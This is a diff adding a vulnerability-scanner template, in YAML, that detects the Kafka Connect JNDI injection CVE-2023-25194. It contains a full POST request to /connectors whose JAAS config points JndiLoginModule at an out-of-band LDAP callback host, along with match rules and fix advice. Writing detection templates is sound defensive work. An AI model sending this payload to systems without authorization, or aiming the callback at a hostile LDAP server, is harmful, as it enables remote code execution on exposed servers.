@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2845
+CVEId: CVE-2023-25194
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /connectors
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "name": "xxx",
+      "config": {
+      "connector.class": "io.debezium.connector.mysql.MySqlConnector",
+      "database.hostname": "$oobDomain",
+      "database.port": "3306",
+      "database.user": "root",
+      "database.password": "xxxx",
+      "database.server.id": "xxxx",
+      "database.server.name": "xxxx",
+      "database.history.kafka.bootstrap.servers": "$oobDomain:9092",
+      "database.history.kafka.topic": "xxxx",   	"database.history.producer.security.protocol": "SASL_SSL",
+      "database.history.producer.sasl.mechanism": "PLAIN",
+      "database.history.producer.sasl.jaas.config": "com.sun.security.auth.module.JndiLoginModule required user.provider.url=\"ldap://$oobDomain\" useFirstPass=\"true\" serviceName=\"x\" debug=\"true\" group.provider.url=\"xxx\";"
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：反序列化/JNDI 指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-502
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Kafka Connect JNDI注入(CVE-2023-25194)
+    Description: |-
+      Kafka Connect是一种用于在Apache Kafka和其他系统之间可扩展且可靠地流式传输数据的工具。它使快速定义将大量数据移入和移出Kafka的连接器变得简单。Kafka Connect可以摄取整个数据库或从所有应用程序服务器收集指标到Kafka主题中，使数据可用于低延迟的流处理。
+      反序列化/JNDI 地址指向反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网、JDK 受限或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Apache Kafka Connect JNDI注入(CVE-2023-25194)
+  en:
+    Name: Apache Deserialization (OOB)
+    Description: |-
+      Deserialization/JNDI points at the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses without egress, on restricted JDKs, or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2023-25194
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
